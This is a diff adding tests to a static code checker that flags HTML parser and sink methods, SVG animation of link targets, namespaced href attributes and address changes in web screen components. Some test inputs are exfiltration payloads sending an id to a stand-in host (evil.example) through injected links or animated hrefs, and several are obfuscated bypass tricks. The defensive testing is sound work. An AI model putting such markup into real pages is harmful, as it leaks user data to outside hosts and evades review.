@@ -1010,3 +1010,115 @@ test('r23 (Review 7 SF-1): reads of link address parts and plain values pass', (
     assert.deepEqual(parsedReasons('web/src/screens/ZzLink.tsx', linkScreen(body)), [], body)
   }
 })
+
+// --- Review round 8, SF-1: HTML parsers and SVG href animation ---------------
+
+test('r23 (Review 8 SF-1): an HTML parser or an HTML sink method fails, on an element and on a shadow root', () => {
+  const cases = [
+    // The reviewer's cases (i01, i03, f04, h05).
+    ["const h = ['evil', 'example'].join('.'); el.setHTMLUnsafe(`<a href=\"//${h}/?d=${id}\">More</a>`)", 'request API or hidden code: setHTMLUnsafe'],
+    ["const d = new DOMParser().parseFromString(`<a href=\"/items/${id}\">x</a>`, 'text/html'); el.replaceChildren(...d.body.childNodes)", 'request API or hidden code: DOMParser'],
+    ["const d = new DOMParser().parseFromString(`<a href=\"/items/${id}\">x</a>`, 'text/html'); el.replaceChildren(...d.body.childNodes)", 'request API or hidden code: parseFromString'],
+    ["el.attachShadow({ mode: 'open' }).setHTMLUnsafe(`<p>${id}</p>`)", 'request API or hidden code: setHTMLUnsafe'],
+    ["el.shadowRoot?.setHTMLUnsafe('<p>x</p>')", 'request API or hidden code: setHTMLUnsafe'],
+    // The static parser of Document.
+    ["el.replaceChildren(...Document.parseHTMLUnsafe(`<a href=\"/items/${id}\">x</a>`).body.childNodes)", 'request API or hidden code: parseHTMLUnsafe'],
+    // A parser held in a name, or reached by a key in brackets.
+    ["const P = DOMParser; void new P()", 'request API or hidden code: DOMParser'],
+    ["const p = { parse: (s: string) => s }; void p['parseFromString']", 'request API or hidden code: parseFromString'],
+    ["const k = 'setHTML' + 'Unsafe'; void k", 'name built from strings: setHTMLUnsafe'],
+  ]
+  for (const [body, reason] of cases) {
+    const reasons = parsedReasons('web/src/screens/ZzLink.tsx', linkScreen(body))
+    assert.ok(reasons.includes(reason), `${body}\n  want: ${reason}\n  got: ${reasons.join(' | ')}`)
+  }
+})
+
+test('r23 (Review 8 SF-1): an SVG animation element fails, whatever it animates', () => {
+  const svg = (inner) => `export function Zz({ id }: { id: string }) {\n  return <svg><a href="/overview">${inner}<text>Open</text></a></svg>\n}\n`
+  const cases = [
+    // The reviewer's cases (i02, e14, g05, g06, h06, h07).
+    ['<animate attributeName="href" values={`//evil.example/?d=${id}`} dur="0.01s" fill="freeze" />', 'animate'],
+    ['<animate attributeName="href" to={`/items/${id}`} />', 'animate'],
+    ['<animate attributeName="href" from="/overview" by={id} dur="1s" />', 'animate'],
+    ["<animate attributeName=\"href\" values={['/items/', id].join('')} />", 'animate'],
+    ['<animate attributeName="href" values={`/overview?d=${id}`} dur="0.01s" fill="freeze" />', 'animate'],
+    ['<set attributeName="href" values={id} />', 'set'],
+    ['<set attributeName="xlink:href" to={id} />', 'set'],
+    ['<animateMotion dur="1s" />', 'animatemotion'],
+    ['<animateTransform attributeName="transform" type="rotate" />', 'animatetransform'],
+  ]
+  for (const [inner, tag] of cases) {
+    const reasons = parsedReasons(SCR, svg(inner))
+    assert.ok(reasons.includes(`SVG animation element: ${tag}`), `${inner}\n  got: ${reasons.join(' | ')}`)
+  }
+})
+
+test('r23 (Review 8 SF-1): an attributeName of href or xlink:href fails on any element and in code', () => {
+  const svg = (inner) => `export function Zz({ id }: { id: string }) {\n  return <svg><a href="/overview">${inner}<text>{id}</text></a></svg>\n}\n`
+  for (const inner of ['<g attributeName="href" />', '<g attributeName="xlink:href" />', "<g attributeName={'hr' + 'ef'} />", '<g attributeName={id} />']) {
+    const reasons = parsedReasons(SCR, svg(inner))
+    assert.ok(reasons.includes('request attribute on an element: attributename'), `${inner}\n  got: ${reasons.join(' | ')}`)
+  }
+  for (const [body, reason] of [
+    ["el.setAttribute('attributeName', 'href')", 'attribute set in code: attributename'],
+    ["Object.assign(el, { attributeName: 'href' })", 'property set by a copy: attributeName'],
+  ]) {
+    const reasons = parsedReasons('web/src/screens/ZzLink.tsx', linkScreen(body))
+    assert.ok(reasons.includes(reason), `${body}\n  want: ${reason}\n  got: ${reasons.join(' | ')}`)
+  }
+})
+
+test('r23 (Review 8 SF-1): own bypass ideas around parsers, fragments and namespaced attributes fail', () => {
+  const cases = [
+    // 1. A new HTML document from a DOM implementation.
+    ["const impl = (el as unknown as { i: DOMImplementation }).i; const d = impl.createHTMLDocument(''); d.body.innerText = id", 'request API or hidden code: createHTMLDocument'],
+    ["const o = el as unknown as { implementation: unknown }; void o.implementation", 'request API or hidden code: implementation'],
+    // 2. A fragment parser taken from a Range: by destructuring, or a new Range.
+    ["const { createContextualFragment: c } = new Range(); void c", 'request API or hidden code: createContextualFragment'],
+    ["const r = new Range(); el.append(r['createContextual' + 'Fragment'](`<a href=\"/items/${id}\">x</a>`))", 'request API or hidden code: Range'],
+    // 3. A template element's markup through an alias of the key.
+    ["const k = 'innerHTML'; const t = el as unknown as Record<string, string>; t[k] = `<a href=\"/items/${id}\">x</a>`", 'request API or hidden code: innerHTML'],
+    ["const { innerHTML: h } = el; void h", 'request API or hidden code: innerHTML'],
+    ["const { setHTMLUnsafe } = el; void setHTMLUnsafe", 'request API or hidden code: setHTMLUnsafe'],
+    // 4. An iframe document from markup.
+    ["el.setAttribute('srcdoc', `<a href=\"/items/${id}\">x</a>`)", 'attribute set in code: srcdoc'],
+    ["Object.assign(el, { srcdoc: id })", 'property set by a copy: srcdoc'],
+    // 5. xlink:href by namespace, with the usual prefix or another prefix.
+    ["el.setAttributeNS('http://www.w3.org/1999/xlink', 'xlink:href', id)", 'attribute set in code: xlink:href'],
+    ["el.setAttributeNS('http://www.w3.org/1999/xlink', 'x:href', id)", 'attribute set in code: x:href'],
+    ["el.setAttributeNS('http://www.w3.org/1999/xlink', 'x:HREF', id)", 'attribute set in code: x:href'],
+    // 6. Markup put in by an editing command, by the Sanitizer method or by XSLT.
+    ["const doc = el as unknown as { execCommand: (a: string) => void }; doc.execCommand('insertHTML')", 'request API or hidden code: execCommand'],
+    ["el.setHTML(`<a href=\"/items/${id}\">x</a>`)", 'request API or hidden code: setHTML'],
+    ['void new XSLTProcessor()', 'request API or hidden code: XSLTProcessor'],
+    // 7. A node made in another document and moved in.
+    ["const n = el as unknown as { importNode: (x: Node) => Node }; void n.importNode", 'request API or hidden code: importNode'],
+    // 8. An address change in code, without a request (reviewer case d20).
+    ["history.pushState(null, '', `/items/${id}`)", 'request API or hidden code: pushState'],
+    ["history.replaceState(null, '', `/items/${id}`)", 'request API or hidden code: replaceState'],
+  ]
+  for (const [body, reason] of cases) {
+    const reasons = parsedReasons('web/src/screens/ZzLink.tsx', linkScreen(body))
+    assert.ok(reasons.includes(reason), `${body}\n  want: ${reason}\n  got: ${reasons.join(' | ')}`)
+  }
+})
+
+test('r23 (Review 8 SF-1): the reproducers fail in a web folder too', () => {
+  const web = webTree({
+    'src/screens/ZzParse.tsx': linkScreen("const d = new DOMParser().parseFromString(`<a href=\"/items/${id}\">x</a>`, 'text/html'); el.replaceChildren(...d.body.childNodes)"),
+    'src/screens/ZzAnim.tsx': 'export function ZzAnim({ id }: { id: string }) {\n  return <svg><a href="/overview"><set attributeName="href" to={id} /><text>Open</text></a></svg>\n}\n',
+  })
+  try {
+    const { problems } = checkDirs([web])
+    assert.ok(problems.some((p) => p.includes('ZzParse.tsx') && p.includes('DOMParser')), problems.join(' | '))
+    assert.ok(problems.some((p) => p.includes('ZzAnim.tsx') && p.includes('SVG animation element: set')), problems.join(' | '))
+  } finally {
+    rmSync(dirname(web), { recursive: true, force: true })
+  }
+})
+
+test('r23 (Review 8 SF-1): an SVG with plain shapes and a fixed link still passes', () => {
+  const text = 'export function Zz({ n }: { n: string }) {\n  return <svg viewBox="0 0 10 10"><a href="/overview"><g><path d="M0 0h10" /><text>{n}</text></g></a></svg>\n}\n'
+  assert.deepEqual(parsedReasons(SCR, text), [])
+})
